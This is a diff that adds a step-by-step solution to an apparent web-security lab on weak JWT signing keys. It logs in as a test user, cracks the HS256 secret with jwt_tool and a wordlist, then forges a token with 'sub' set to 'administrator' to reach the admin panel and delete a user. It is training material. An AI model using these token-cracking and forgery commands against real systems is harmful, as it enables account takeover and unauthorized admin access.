@@ -72,6 +72,24 @@ You can log in to your own account using the following credentials: `wiener:pete
 
 - Solution
 
+    1. Log in as `wiener:peter`.
+    2. Notice in the requests the cookie is a JWT token.
+    3. Try accessing `/admin`, export (**`x4`**) the request.
+    4. Run `jwt_tool`.
+        ```sh
+        jwt_tool.py -r request.txt
+        ```
+        Observe the decoded token values.
+    5. Since there is no signature we have to make one and use a dictionary to crack it.
+        ```sh
+        jwt_tool.py -r request.txt -C -d jwt.secrets.list
+        ```
+    6. Once the correct key is found use it to make a request.
+        ```sh
+        jwt_tool.py -r request.txt -S hs256 -p "secret1" -I -pc sub -pv administrator -v
+        ```
+    7. Go back to mitmproxy, observer the request that was sent using jwt_tool. Copy the cookie value and paste it to browser.
+    8. Access `/admin` panel and delete Carlilto.
 
 </details>
 
